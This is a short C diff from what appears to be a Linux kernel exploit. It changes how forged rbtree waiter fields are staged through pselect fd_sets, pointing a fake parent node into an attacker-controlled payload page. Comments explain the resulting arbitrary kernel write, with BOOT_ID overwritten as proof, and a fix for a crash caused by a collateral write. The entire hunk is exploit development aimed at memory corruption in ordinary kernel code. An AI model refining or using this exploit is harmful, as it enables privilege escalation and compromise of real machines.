@@ -227,12 +227,20 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     const char *m = getenv("SLIDE_SHAPE");
     k40_shape = (m && !strcmp(m, "k40"));
   }
+  /* k40-shape parent: scratch node in OUR payload page (zeroed region at
+   * fake_lock+0x200). The [7] erase writes *(BOOT_ID) = parent (proof of
+   * arbitrary write) and its collateral __rb_change_child write lands at
+   * parent+0x08 = our page (the parent->rb_left==node compare can never
+   * match an unknown stack address). The original LOGGERS parent's +8
+   * collateral crashed munch on the first fired write — that offset was
+   * analogy-derived, never live-verified. */
+  uint64_t k40_parent = fake_lock ? (uint64_t)((uintptr_t)fake_lock + 0x200) : 1;
   struct slide_waiter_word {
     int word;
     uint64_t value;
     const char *name;
   } words[] = {
-    {0, k40_shape ? SLIDE_LOGGERS_0_1 : 1, "tree_parent_color"},
+    {0, k40_shape ? k40_parent : 1, "tree_parent_color"},
     {1, 0, "tree_right"},
     {2, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "tree_left"},
     {3, k40_shape ? 0 : SLIDE_LOGGERS_0_1, "pi_parent_color"},
